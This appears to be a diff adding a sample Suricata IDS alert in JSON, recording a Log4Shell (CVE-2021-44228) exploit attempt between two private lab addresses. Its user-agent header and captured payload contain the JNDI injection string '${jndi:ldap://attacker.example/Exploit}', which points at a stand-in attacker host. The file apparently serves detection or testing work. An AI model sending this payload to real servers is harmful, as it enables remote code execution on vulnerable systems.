@@ -1,0 +1,50 @@
+{
+  "timestamp": "2026-05-25T03:47:11.421337+0800",
+  "flow_id": 1928374650192834,
+  "in_iface": "lo",
+  "event_type": "alert",
+  "src_ip": "10.0.2.15",
+  "src_port": 56823,
+  "dest_ip": "10.0.2.30",
+  "dest_port": 8080,
+  "proto": "TCP",
+  "tx_id": 0,
+  "alert": {
+    "action": "allowed",
+    "gid": 1,
+    "signature_id": 2034647,
+    "rev": 4,
+    "signature": "ET EXPLOIT Apache log4j RCE Attempt (Outbound LDAP)",
+    "category": "Web Application Attack",
+    "severity": 1,
+    "metadata": {
+      "affected_product": ["Apache_log4j"],
+      "attack_target": ["Server_Endpoint"],
+      "created_at": ["2021_12_10"],
+      "cve": ["CVE_2021_44228"],
+      "deployment": ["Perimeter"],
+      "former_category": ["EXPLOIT"],
+      "performance_impact": ["Low"],
+      "signature_severity": ["Major"],
+      "updated_at": ["2022_01_07"]
+    }
+  },
+  "http": {
+    "hostname": "10.0.2.30",
+    "url": "/",
+    "http_user_agent": "${jndi:ldap://attacker.example/Exploit}",
+    "http_content_type": "application/x-www-form-urlencoded",
+    "http_method": "GET",
+    "protocol": "HTTP/1.1",
+    "status": 200,
+    "length": 1024
+  },
+  "app_proto": "http",
+  "flow": {
+    "pkts_toserver": 4,
+    "pkts_toclient": 4,
+    "bytes_toserver": 521,
+    "bytes_toclient": 1284
+  },
+  "payload_printable": "GET / HTTP/1.1\r\nHost: 10.0.2.30:8080\r\nUser-Agent: ${jndi:ldap://attacker.example/Exploit}\r\n..."
+}
